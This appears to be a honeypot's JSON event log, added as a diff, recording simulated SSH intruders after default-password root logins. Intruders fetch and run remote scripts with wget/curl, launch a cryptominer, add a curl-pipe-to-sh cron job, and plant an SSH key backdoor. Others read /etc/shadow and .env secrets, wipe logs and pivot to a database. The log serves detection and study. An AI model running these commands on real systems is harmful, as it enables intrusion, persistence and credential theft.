@@ -1,0 +1,172 @@
+{"t": 1798435658.592, "ev": "open", "version": "2.0.0", "front": "files", "landlock": 0, "mac": true}
+{"t": 1798435658.771, "ev": "knock", "id": "9a682ab18e", "ip": "203.0.113.26", "client": "SSH-2.0-AsyncSSH_2.25.0", "hassh": "1ad792c147a8e901fde5b196a3f702ec"}
+{"t": 1798435658.773, "ev": "knock", "id": "c0bf04e09d", "ip": "203.0.113.20", "client": "SSH-2.0-AsyncSSH_2.25.0", "hassh": "1ad792c147a8e901fde5b196a3f702ec"}
+{"t": 1798435658.773, "ev": "knock", "id": "2b5e5fe765", "ip": "203.0.113.23", "client": "SSH-2.0-AsyncSSH_2.25.0", "hassh": "1ad792c147a8e901fde5b196a3f702ec"}
+{"t": 1798435658.775, "ev": "knock", "id": "81ef6d0400", "ip": "203.0.113.77", "client": "SSH-2.0-AsyncSSH_2.25.0", "hassh": "1ad792c147a8e901fde5b196a3f702ec"}
+{"t": 1798435658.776, "ev": "knock", "id": "f2892b7301", "ip": "203.0.113.22", "client": "SSH-2.0-AsyncSSH_2.25.0", "hassh": "1ad792c147a8e901fde5b196a3f702ec"}
+{"t": 1798435658.777, "ev": "knock", "id": "748873e687", "ip": "203.0.113.24", "client": "SSH-2.0-AsyncSSH_2.25.0", "hassh": "1ad792c147a8e901fde5b196a3f702ec"}
+{"t": 1798435658.777, "ev": "knock", "id": "89f0a0f4b5", "ip": "203.0.113.21", "client": "SSH-2.0-AsyncSSH_2.25.0", "hassh": "1ad792c147a8e901fde5b196a3f702ec"}
+{"t": 1798435658.778, "ev": "knock", "id": "283ab0ac40", "ip": "203.0.113.25", "client": "SSH-2.0-AsyncSSH_2.25.0", "hassh": "1ad792c147a8e901fde5b196a3f702ec"}
+{"t": 1798435658.779, "ev": "knock", "id": "1eeb7dbc3f", "ip": "203.0.113.28", "client": "SSH-2.0-AsyncSSH_2.25.0", "hassh": "1ad792c147a8e901fde5b196a3f702ec"}
+{"t": 1798435658.781, "ev": "knock", "id": "3429071dbb", "ip": "203.0.113.27", "client": "SSH-2.0-AsyncSSH_2.25.0", "hassh": "1ad792c147a8e901fde5b196a3f702ec"}
+{"t": 1798435658.781, "ev": "knock", "id": "8e28de9bc9", "ip": "203.0.113.29", "client": "SSH-2.0-AsyncSSH_2.25.0", "hassh": "1ad792c147a8e901fde5b196a3f702ec"}
+{"t": 1798435658.787, "ev": "login", "id": "9a682ab18e", "ip": "203.0.113.26", "user": "root", "password": "123456", "ok": false}
+{"t": 1798435658.788, "ev": "login", "id": "c0bf04e09d", "ip": "203.0.113.20", "user": "root", "password": "123456", "ok": true}
+{"t": 1798435658.789, "ev": "login", "id": "2b5e5fe765", "ip": "203.0.113.23", "user": "root", "password": "123456", "ok": true}
+{"t": 1798435658.79, "ev": "login", "id": "81ef6d0400", "ip": "203.0.113.77", "user": "root", "password": "123456", "ok": true}
+{"t": 1798435658.791, "ev": "login", "id": "f2892b7301", "ip": "203.0.113.22", "user": "root", "password": "123456", "ok": true}
+{"t": 1798435658.792, "ev": "login", "id": "748873e687", "ip": "203.0.113.24", "user": "root", "password": "123456", "ok": true}
+{"t": 1798435658.792, "ev": "login", "id": "89f0a0f4b5", "ip": "203.0.113.21", "user": "root", "password": "123456", "ok": false}
+{"t": 1798435658.792, "ev": "login", "id": "283ab0ac40", "ip": "203.0.113.25", "user": "root", "password": "123456", "ok": true}
+{"t": 1798435658.794, "ev": "login", "id": "1eeb7dbc3f", "ip": "203.0.113.28", "user": "root", "password": "123456", "ok": false}
+{"t": 1798435658.853, "ev": "login", "id": "3429071dbb", "ip": "203.0.113.27", "user": "root", "password": "123456", "ok": false}
+{"t": 1798435658.854, "ev": "login", "id": "8e28de9bc9", "ip": "203.0.113.29", "user": "root", "password": "123456", "ok": false}
+{"t": 1798435658.863, "ev": "command", "id": "c0bf04e09d", "ip": "203.0.113.20", "text": "uname -s -v -n -r -m", "n": 1}
+{"t": 1798435658.864, "ev": "look", "id": "c0bf04e09d", "ip": "203.0.113.20", "at": "system", "how": "uname -s -v -n -r -m"}
+{"t": 1798435658.865, "ev": "command", "id": "2b5e5fe765", "ip": "203.0.113.23", "text": "ps aux | grep -v grep | grep kdevtmpfsi", "n": 1}
+{"t": 1798435658.866, "ev": "look", "id": "2b5e5fe765", "ip": "203.0.113.23", "at": "processes", "how": "ps aux"}
+{"t": 1798435658.873, "ev": "command", "id": "f2892b7301", "ip": "203.0.113.22", "text": "cd ~; chattr -ia .ssh; lockr -ia .ssh", "n": 1}
+{"t": 1798435658.874, "ev": "file", "id": "f2892b7301", "ip": "203.0.113.22", "op": "chattr", "path": "-ia .ssh"}
+{"t": 1798435658.874, "ev": "unknown", "id": "f2892b7301", "ip": "203.0.113.22", "name": "lockr"}
+{"t": 1798435658.875, "ev": "command", "id": "748873e687", "ip": "203.0.113.24", "text": "cd /tmp || cd /var/run || cd /mnt; wget http://203.0.113.7/bins.sh; curl -O http://203.0.113.7/bins.sh; chmod 777 bins.sh; sh bins.sh; rm -rf *", "n": 1}
+{"t": 1798435658.876, "ev": "url", "id": "748873e687", "ip": "203.0.113.24", "url": "http://203.0.113.7/bins.sh", "tool": "wget", "name": "bins.sh"}
+{"t": 1798435658.876, "ev": "command", "id": "283ab0ac40", "ip": "203.0.113.25", "text": "/bin/busybox ECCHI", "n": 1}
+{"t": 1798435658.887, "ev": "close", "id": "c0bf04e09d", "ip": "203.0.113.20", "seconds": 0.2, "commands": 1, "tries": 1, "why": "done"}
+{"t": 1798435658.892, "ev": "command", "id": "2b5e5fe765", "ip": "203.0.113.23", "text": "pkill -9 kdevtmpfsi; rm -rf /tmp/.x", "n": 2}
+{"t": 1798435658.893, "ev": "rival", "id": "2b5e5fe765", "ip": "203.0.113.23", "how": "pkill -9 kdevtmpfsi"}
+{"t": 1798435658.893, "ev": "delete", "id": "2b5e5fe765", "ip": "203.0.113.23", "path": "/tmp/.x"}
+{"t": 1798435658.896, "ev": "command", "id": "f2892b7301", "ip": "203.0.113.22", "text": "cd ~ && rm -rf .ssh && mkdir .ssh && echo \"ssh-rsa AAAAB3NzaC1yc2EAAAADAQABAAABAQDtestonlyROOM225 bot@example\">>.ssh/authorized_keys && chmod -R go= ~/.ssh && cd ~", "n": 2}
+{"t": 1798435658.896, "ev": "delete", "id": "f2892b7301", "ip": "203.0.113.22", "path": "/root/.ssh"}
+{"t": 1798435658.897, "ev": "write", "id": "f2892b7301", "ip": "203.0.113.22", "path": "/root/.ssh/authorized_keys", "text": "ssh-rsa AAAAB3NzaC1yc2EAAAADAQABAAABAQDtestonlyROOM225 bot@example\n", "size": 67, "op": "append"}
+{"t": 1798435658.897, "ev": "key", "id": "f2892b7301", "ip": "203.0.113.22", "kind": "ssh-rsa", "print": "d88e5f6ccf590be3e68a5bb131612950", "note": "bot@example"}
+{"t": 1798435658.898, "ev": "file", "id": "f2892b7301", "ip": "203.0.113.22", "op": "chmod go=", "path": "/root/.ssh"}
+{"t": 1798435658.898, "ev": "file", "id": "f2892b7301", "ip": "203.0.113.22", "op": "chmod go=", "path": "/root/.ssh/authorized_keys"}
+{"t": 1798435658.898, "ev": "command", "id": "283ab0ac40", "ip": "203.0.113.25", "text": "cat /proc/mounts; /bin/busybox KDQOW", "n": 2}
+{"t": 1798435658.899, "ev": "look", "id": "283ab0ac40", "ip": "203.0.113.25", "at": "disks", "how": "/proc/mounts"}
+{"t": 1798435658.957, "ev": "command", "id": "2b5e5fe765", "ip": "203.0.113.23", "text": "cd /tmp; wget -q http://203.0.113.6/xmrig -O .m; chmod +x .m; ./.m -o stratum+tcp://198.51.100.7:3333", "n": 3}
+{"t": 1798435658.958, "ev": "url", "id": "2b5e5fe765", "ip": "203.0.113.23", "url": "http://203.0.113.6/xmrig", "tool": "wget", "name": "xmrig"}
+{"t": 1798435658.959, "ev": "command", "id": "f2892b7301", "ip": "203.0.113.22", "text": "cat /proc/cpuinfo | grep name | wc -l", "n": 3}
+{"t": 1798435658.96, "ev": "look", "id": "f2892b7301", "ip": "203.0.113.22", "at": "processor", "how": "/proc/cpuinfo"}
+{"t": 1798435658.963, "ev": "command", "id": "283ab0ac40", "ip": "203.0.113.25", "text": "cd /dev/shm; dd bs=52 count=1 if=/bin/echo || while read i; do echo $i; done < /bin/echo", "n": 3}
+{"t": 1798435658.968, "ev": "bait", "id": "283ab0ac40", "ip": "203.0.113.25", "path": "/usr/bin/echo", "words": []}
+{"t": 1798435658.974, "ev": "close", "id": "283ab0ac40", "ip": "203.0.113.25", "seconds": 0.3, "commands": 3, "tries": 1, "why": "done", "error": "ProtocolError"}
+{"t": 1798435659.944, "ev": "command", "id": "81ef6d0400", "ip": "203.0.113.77", "text": "w", "n": 1}
+{"t": 1798435659.944, "ev": "look", "id": "81ef6d0400", "ip": "203.0.113.77", "at": "who", "how": "w"}
+{"t": 1798435660.059, "ev": "file", "id": "2b5e5fe765", "ip": "203.0.113.23", "op": "chmod +x", "path": "/tmp/.m"}
+{"t": 1798435660.06, "ev": "run", "id": "2b5e5fe765", "ip": "203.0.113.23", "path": "/tmp/.m", "kind": "program"}
+{"t": 1798435660.28, "ev": "close", "id": "3429071dbb", "ip": "203.0.113.27", "seconds": 1.6, "commands": 0, "tries": 1, "why": "never got in", "error": "ConnectionLost"}
+{"t": 1798435660.287, "ev": "knock", "id": "72c05f0697", "ip": "203.0.113.27", "client": "SSH-2.0-AsyncSSH_2.25.0", "hassh": "1ad792c147a8e901fde5b196a3f702ec"}
+{"t": 1798435660.288, "ev": "login", "id": "72c05f0697", "ip": "203.0.113.27", "user": "root", "password": "123456", "ok": false}
+{"t": 1798435660.364, "ev": "close", "id": "2b5e5fe765", "ip": "203.0.113.23", "seconds": 1.7, "commands": 3, "tries": 1, "why": "done"}
+{"t": 1798435660.38, "ev": "url", "id": "748873e687", "ip": "203.0.113.24", "url": "http://203.0.113.7/bins.sh", "tool": "curl", "name": "bins.sh"}
+{"t": 1798435660.648, "ev": "close", "id": "8e28de9bc9", "ip": "203.0.113.29", "seconds": 2.0, "commands": 0, "tries": 1, "why": "never got in", "error": "ConnectionLost"}
+{"t": 1798435660.654, "ev": "knock", "id": "dcd35a96cb", "ip": "203.0.113.29", "client": "SSH-2.0-AsyncSSH_2.25.0", "hassh": "1ad792c147a8e901fde5b196a3f702ec"}
+{"t": 1798435660.655, "ev": "login", "id": "dcd35a96cb", "ip": "203.0.113.29", "user": "root", "password": "123456", "ok": true}
+{"t": 1798435660.7, "ev": "close", "id": "9a682ab18e", "ip": "203.0.113.26", "seconds": 2.0, "commands": 0, "tries": 1, "why": "never got in", "error": "ConnectionLost"}
+{"t": 1798435660.705, "ev": "knock", "id": "54df14d03b", "ip": "203.0.113.26", "client": "SSH-2.0-AsyncSSH_2.25.0", "hassh": "1ad792c147a8e901fde5b196a3f702ec"}
+{"t": 1798435660.706, "ev": "login", "id": "54df14d03b", "ip": "203.0.113.26", "user": "root", "password": "123456", "ok": true}
+{"t": 1798435660.709, "ev": "command", "id": "54df14d03b", "ip": "203.0.113.26", "text": "cat /root/.bash_history", "n": 1}
+{"t": 1798435660.709, "ev": "bait", "id": "54df14d03b", "ip": "203.0.113.26", "path": "/root/.bash_history", "words": ["db"]}
+{"t": 1798435660.713, "ev": "command", "id": "54df14d03b", "ip": "203.0.113.26", "text": "cat /etc/shadow", "n": 2}
+{"t": 1798435660.713, "ev": "file", "id": "54df14d03b", "ip": "203.0.113.26", "op": "read", "path": "/etc/shadow"}
+{"t": 1798435660.717, "ev": "command", "id": "54df14d03b", "ip": "203.0.113.26", "text": "ls -la /root/.ssh /home/*/.ssh", "n": 3}
+{"t": 1798435660.718, "ev": "file", "id": "54df14d03b", "ip": "203.0.113.26", "op": "list", "path": "/root/.ssh"}
+{"t": 1798435660.718, "ev": "file", "id": "54df14d03b", "ip": "203.0.113.26", "op": "list", "path": "/home/deploy/.ssh"}
+{"t": 1798435660.718, "ev": "file", "id": "54df14d03b", "ip": "203.0.113.26", "op": "list", "path": "/home/noor/.ssh"}
+{"t": 1798435660.718, "ev": "file", "id": "54df14d03b", "ip": "203.0.113.26", "op": "list", "path": "/home/tomas/.ssh"}
+{"t": 1798435660.719, "ev": "file", "id": "54df14d03b", "ip": "203.0.113.26", "op": "list", "path": "/home/ubuntu/.ssh"}
+{"t": 1798435660.724, "ev": "command", "id": "54df14d03b", "ip": "203.0.113.26", "text": "cat /opt/borealine/.env", "n": 4}
+{"t": 1798435660.724, "ev": "bait", "id": "54df14d03b", "ip": "203.0.113.26", "path": "/opt/borealine/.env", "words": ["portal"]}
+{"t": 1798435660.726, "ev": "close", "id": "1eeb7dbc3f", "ip": "203.0.113.28", "seconds": 2.1, "commands": 0, "tries": 1, "why": "never got in", "error": "ConnectionLost"}
+{"t": 1798435660.731, "ev": "command", "id": "54df14d03b", "ip": "203.0.113.26", "text": "find / -name '*.env' -type f", "n": 5}
+{"t": 1798435660.777, "ev": "close", "id": "54df14d03b", "ip": "203.0.113.26", "seconds": 0.1, "commands": 5, "tries": 1, "why": "done"}
+{"t": 1798435660.777, "ev": "knock", "id": "28d4e9bf52", "ip": "203.0.113.28", "client": "SSH-2.0-AsyncSSH_2.25.0", "hassh": "1ad792c147a8e901fde5b196a3f702ec"}
+{"t": 1798435660.778, "ev": "login", "id": "28d4e9bf52", "ip": "203.0.113.28", "user": "root", "password": "123456", "ok": false}
+{"t": 1798435661.094, "ev": "close", "id": "89f0a0f4b5", "ip": "203.0.113.21", "seconds": 2.4, "commands": 0, "tries": 1, "why": "never got in", "error": "ConnectionLost"}
+{"t": 1798435661.099, "ev": "knock", "id": "775f256dd0", "ip": "203.0.113.21", "client": "SSH-2.0-AsyncSSH_2.25.0", "hassh": "1ad792c147a8e901fde5b196a3f702ec"}
+{"t": 1798435661.101, "ev": "login", "id": "775f256dd0", "ip": "203.0.113.21", "user": "root", "password": "123456", "ok": true}
+{"t": 1798435661.103, "ev": "command", "id": "775f256dd0", "ip": "203.0.113.21", "text": "uname -a; nproc; uptime -p", "n": 1}
+{"t": 1798435661.104, "ev": "look", "id": "775f256dd0", "ip": "203.0.113.21", "at": "system", "how": "uname -a"}
+{"t": 1798435661.104, "ev": "look", "id": "775f256dd0", "ip": "203.0.113.21", "at": "processor", "how": "nproc"}
+{"t": 1798435661.105, "ev": "look", "id": "775f256dd0", "ip": "203.0.113.21", "at": "age", "how": "uptime -p"}
+{"t": 1798435661.108, "ev": "close", "id": "775f256dd0", "ip": "203.0.113.21", "seconds": 0.0, "commands": 1, "tries": 1, "why": "done"}
+{"t": 1798435661.524, "ev": "person", "id": "81ef6d0400", "ip": "203.0.113.77", "yes": true, "why": "types key by key"}
+{"t": 1798435661.525, "ev": "command", "id": "81ef6d0400", "ip": "203.0.113.77", "text": "ls -la", "n": 2}
+{"t": 1798435661.525, "ev": "file", "id": "81ef6d0400", "ip": "203.0.113.77", "op": "list", "path": "/root"}
+{"t": 1798435661.681, "ev": "file", "id": "748873e687", "ip": "203.0.113.24", "op": "chmod 777", "path": "/tmp/bins.sh"}
+{"t": 1798435661.681, "ev": "file", "id": "748873e687", "ip": "203.0.113.24", "op": "read", "path": "/tmp/bins.sh"}
+{"t": 1798435661.681, "ev": "run", "id": "748873e687", "ip": "203.0.113.24", "path": "/tmp/bins.sh", "kind": "script"}
+{"t": 1798435661.682, "ev": "delete", "id": "748873e687", "ip": "203.0.113.24", "path": "/tmp/bins.sh"}
+{"t": 1798435661.685, "ev": "subsystem", "id": "748873e687", "ip": "203.0.113.24", "name": "sftp"}
+{"t": 1798435661.69, "ev": "upload", "id": "748873e687", "ip": "203.0.113.24", "how": "sftp", "path": "/tmp/redtail.x86_64", "name": "redtail.x86_64", "size": 5220, "md5": "4d158d6432317890fea336c4ad3877d8", "sha1": "42cc01dce1938cf2ae4abf02cdff1835c3108548", "sha256": "5b59f05f2faf7ed2c7e9100a1797112edf60e2c97a31e82ee9d6706df58f2524", "seconds": 0.0, "kind": "program", "arch": "x86-64", "static": true, "mode": "0644"}
+{"t": 1798435661.693, "ev": "close", "id": "748873e687", "ip": "203.0.113.24", "seconds": 3.0, "commands": 1, "tries": 1, "why": "done"}
+{"t": 1798435661.977, "ev": "command", "id": "f2892b7301", "ip": "203.0.113.22", "text": "echo \"root:Pw5abcdefg\"|chpasswd|bash", "n": 4}
+{"t": 1798435661.977, "ev": "password", "id": "f2892b7301", "ip": "203.0.113.22", "user": "root", "new": "Pw5abcdefg"}
+{"t": 1798435661.981, "ev": "command", "id": "f2892b7301", "ip": "203.0.113.22", "text": "free -m | grep Mem | awk '{print $2 ,$3, $4, $5, $6, $7}'", "n": 5}
+{"t": 1798435661.981, "ev": "look", "id": "f2892b7301", "ip": "203.0.113.22", "at": "memory", "how": "free -m"}
+{"t": 1798435661.986, "ev": "command", "id": "f2892b7301", "ip": "203.0.113.22", "text": "crontab -l", "n": 6}
+{"t": 1798435661.986, "ev": "look", "id": "f2892b7301", "ip": "203.0.113.22", "at": "services", "how": "crontab -l"}
+{"t": 1798435661.99, "ev": "command", "id": "f2892b7301", "ip": "203.0.113.22", "text": "w", "n": 7}
+{"t": 1798435661.99, "ev": "look", "id": "f2892b7301", "ip": "203.0.113.22", "at": "who", "how": "w"}
+{"t": 1798435661.994, "ev": "command", "id": "f2892b7301", "ip": "203.0.113.22", "text": "uname -m", "n": 8}
+{"t": 1798435661.994, "ev": "look", "id": "f2892b7301", "ip": "203.0.113.22", "at": "system", "how": "uname -m"}
+{"t": 1798435661.997, "ev": "close", "id": "f2892b7301", "ip": "203.0.113.22", "seconds": 3.3, "commands": 8, "tries": 1, "why": "done"}
+{"t": 1798435662.527, "ev": "close", "id": "72c05f0697", "ip": "203.0.113.27", "seconds": 2.2, "commands": 0, "tries": 1, "why": "never got in", "error": "ConnectionLost"}
+{"t": 1798435662.534, "ev": "knock", "id": "b1c5599fdd", "ip": "203.0.113.27", "client": "SSH-2.0-AsyncSSH_2.25.0", "hassh": "1ad792c147a8e901fde5b196a3f702ec"}
+{"t": 1798435662.535, "ev": "login", "id": "b1c5599fdd", "ip": "203.0.113.27", "user": "root", "password": "123456", "ok": true}
+{"t": 1798435662.538, "ev": "command", "id": "b1c5599fdd", "ip": "203.0.113.27", "text": "uname -a", "n": 1}
+{"t": 1798435662.539, "ev": "look", "id": "b1c5599fdd", "ip": "203.0.113.27", "at": "system", "how": "uname -a"}
+{"t": 1798435662.543, "ev": "command", "id": "b1c5599fdd", "ip": "203.0.113.27", "text": "unset HISTFILE; history -c; rm -rf /var/log/wtmp /var/log/btmp /root/.bash_history", "n": 2}
+{"t": 1798435662.544, "ev": "hide", "id": "b1c5599fdd", "ip": "203.0.113.27", "how": "unset HISTFILE"}
+{"t": 1798435662.544, "ev": "hide", "id": "b1c5599fdd", "ip": "203.0.113.27", "how": "history -c"}
+{"t": 1798435662.544, "ev": "delete", "id": "b1c5599fdd", "ip": "203.0.113.27", "path": "/var/log/wtmp"}
+{"t": 1798435662.544, "ev": "delete", "id": "b1c5599fdd", "ip": "203.0.113.27", "path": "/var/log/btmp"}
+{"t": 1798435662.544, "ev": "delete", "id": "b1c5599fdd", "ip": "203.0.113.27", "path": "/root/.bash_history"}
+{"t": 1798435662.548, "ev": "command", "id": "b1c5599fdd", "ip": "203.0.113.27", "text": "ls /var/log", "n": 3}
+{"t": 1798435662.549, "ev": "file", "id": "b1c5599fdd", "ip": "203.0.113.27", "op": "list", "path": "/var/log"}
+{"t": 1798435662.553, "ev": "close", "id": "b1c5599fdd", "ip": "203.0.113.27", "seconds": 0.0, "commands": 3, "tries": 1, "why": "done"}
+{"t": 1798435662.926, "ev": "close", "id": "28d4e9bf52", "ip": "203.0.113.28", "seconds": 2.2, "commands": 0, "tries": 1, "why": "never got in", "error": "ConnectionLost"}
+{"t": 1798435662.931, "ev": "knock", "id": "ac4f12c875", "ip": "203.0.113.28", "client": "SSH-2.0-AsyncSSH_2.25.0", "hassh": "1ad792c147a8e901fde5b196a3f702ec"}
+{"t": 1798435662.932, "ev": "login", "id": "ac4f12c875", "ip": "203.0.113.28", "user": "root", "password": "123456", "ok": true}
+{"t": 1798435663.447, "ev": "command", "id": "81ef6d0400", "ip": "203.0.113.77", "text": "cat notes.txt", "n": 3}
+{"t": 1798435663.447, "ev": "bait", "id": "81ef6d0400", "ip": "203.0.113.77", "path": "/root/notes.txt", "words": ["ftp"]}
+{"t": 1798435663.658, "ev": "command", "id": "dcd35a96cb", "ip": "203.0.113.29", "text": "(crontab -l 2>/dev/null; echo \"*/5 * * * * curl -s http://203.0.113.12/a.sh | sh\") | crontab -", "n": 1}
+{"t": 1798435663.659, "ev": "look", "id": "dcd35a96cb", "ip": "203.0.113.29", "at": "services", "how": "crontab -l"}
+{"t": 1798435663.659, "ev": "look", "id": "dcd35a96cb", "ip": "203.0.113.29", "at": "services", "how": "crontab -"}
+{"t": 1798435663.659, "ev": "cron", "id": "dcd35a96cb", "ip": "203.0.113.29", "text": "*/5 * * * * curl -s http://203.0.113.12/a.sh | sh\n"}
+{"t": 1798435663.663, "ev": "command", "id": "dcd35a96cb", "ip": "203.0.113.29", "text": "crontab -l", "n": 2}
+{"t": 1798435663.666, "ev": "close", "id": "dcd35a96cb", "ip": "203.0.113.29", "seconds": 3.0, "commands": 2, "tries": 1, "why": "done"}
+{"t": 1798435664.922, "ev": "command", "id": "81ef6d0400", "ip": "203.0.113.77", "text": "top", "n": 4}
+{"t": 1798435664.922, "ev": "look", "id": "81ef6d0400", "ip": "203.0.113.77", "at": "processes", "how": "top"}
+{"t": 1798435665.937, "ev": "command", "id": "ac4f12c875", "ip": "203.0.113.28", "text": "echo dW5hbWUgLWE7IGlk | base64 -d | bash", "n": 1}
+{"t": 1798435665.937, "ev": "decode", "id": "ac4f12c875", "ip": "203.0.113.28", "text": "uname -a; id"}
+{"t": 1798435665.938, "ev": "look", "id": "ac4f12c875", "ip": "203.0.113.28", "at": "system", "how": "uname -a"}
+{"t": 1798435665.938, "ev": "look", "id": "ac4f12c875", "ip": "203.0.113.28", "at": "who", "how": "id"}
+{"t": 1798435665.94, "ev": "close", "id": "ac4f12c875", "ip": "203.0.113.28", "seconds": 3.0, "commands": 1, "tries": 1, "why": "done"}
+{"t": 1798435669.076, "ev": "command", "id": "81ef6d0400", "ip": "203.0.113.77", "text": "ls -la /tmp/.x", "n": 5}
+{"t": 1798435669.076, "ev": "file", "id": "81ef6d0400", "ip": "203.0.113.77", "op": "list", "path": "/tmp/.x"}
+{"t": 1798435671.053, "ev": "command", "id": "81ef6d0400", "ip": "203.0.113.77", "text": "cat .ssh/config", "n": 6}
+{"t": 1798435671.053, "ev": "file", "id": "81ef6d0400", "ip": "203.0.113.77", "op": "read", "path": "/root/.ssh/config"}
+{"t": 1798435673.653, "ev": "command", "id": "81ef6d0400", "ip": "203.0.113.77", "text": "ssh deploy@build-01", "n": 7}
+{"t": 1798435673.673, "ev": "move", "id": "81ef6d0400", "ip": "203.0.113.77", "to": "build-01", "role": "build", "user": "deploy", "how": "publickey"}
+{"t": 1798435683.772, "ev": "command", "id": "81ef6d0400", "ip": "203.0.113.77", "text": "docker ps", "n": 8, "as": "deploy", "on": "build-01"}
+{"t": 1798435683.772, "ev": "look", "id": "81ef6d0400", "ip": "203.0.113.77", "at": "containers", "how": "docker ps", "on": "build-01"}
+{"t": 1798435687.816, "ev": "command", "id": "81ef6d0400", "ip": "203.0.113.77", "text": "docker exec -it freight-api-1 sh", "n": 9, "as": "deploy", "on": "build-01"}
+{"t": 1798435687.817, "ev": "look", "id": "81ef6d0400", "ip": "203.0.113.77", "at": "containers", "how": "docker exec -it freight-api-1 sh", "on": "build-01"}
+{"t": 1798435687.83, "ev": "move", "id": "81ef6d0400", "ip": "203.0.113.77", "to": "freight-api-1", "role": "container", "user": "root", "how": "docker", "on": "build-01"}
+{"t": 1798435689.515, "ev": "command", "id": "81ef6d0400", "ip": "203.0.113.77", "text": "cat .env", "n": 10, "on": "freight-api-1"}
+{"t": 1798435689.515, "ev": "bait", "id": "81ef6d0400", "ip": "203.0.113.77", "path": "/app/.env", "words": ["jwt", "jwtb", "portal", "queue"], "on": "freight-api-1"}
+{"t": 1798435690.926, "ev": "command", "id": "81ef6d0400", "ip": "203.0.113.77", "text": "exit", "n": 11, "on": "freight-api-1"}
+{"t": 1798435692.276, "ev": "command", "id": "81ef6d0400", "ip": "203.0.113.77", "text": "exit", "n": 12, "as": "deploy", "on": "build-01"}
+{"t": 1798435693.968, "ev": "command", "id": "81ef6d0400", "ip": "203.0.113.77", "text": "ssh db-01", "n": 13}
+{"t": 1798435693.985, "ev": "move", "id": "81ef6d0400", "ip": "203.0.113.77", "to": "db-01", "role": "db", "user": "root", "how": "publickey"}
+{"t": 1798435695.553, "ev": "command", "id": "81ef6d0400", "ip": "203.0.113.77", "text": "mysql", "n": 14, "on": "db-01"}
+{"t": 1798435695.554, "ev": "look", "id": "81ef6d0400", "ip": "203.0.113.77", "at": "databases", "how": "mysql", "on": "db-01"}
+{"t": 1798435695.554, "ev": "bait", "id": "81ef6d0400", "ip": "203.0.113.77", "path": "/root/.my.cnf", "words": ["dbroot"], "on": "db-01"}
+{"t": 1798435695.554, "ev": "inside-login", "id": "81ef6d0400", "ip": "203.0.113.77", "to": "MariaDB", "user": "root", "password": "GcNdy8CZpRnZdp", "ok": true, "on": "db-01"}
+{"t": 1798435698.014, "ev": "sql", "id": "81ef6d0400", "ip": "203.0.113.77", "text": "show databases", "db": "", "account": "root", "on": "db-01"}
+{"t": 1798435699.753, "ev": "sql", "id": "81ef6d0400", "ip": "203.0.113.77", "text": "use freight", "db": "", "account": "root", "on": "db-01"}
+{"t": 1798435703.492, "ev": "sql", "id": "81ef6d0400", "ip": "203.0.113.77", "text": "select * from shipments limit 3", "db": "freight", "account": "root", "on": "db-01"}
+{"t": 1798435706.228, "ev": "command", "id": "81ef6d0400", "ip": "203.0.113.77", "text": "exit", "n": 15, "on": "db-01"}
+{"t": 1798435707.347, "ev": "command", "id": "81ef6d0400", "ip": "203.0.113.77", "text": "exit", "n": 16}
+{"t": 1798435707.432, "ev": "close", "id": "81ef6d0400", "ip": "203.0.113.77", "seconds": 48.8, "commands": 16, "tries": 1, "why": "left"}
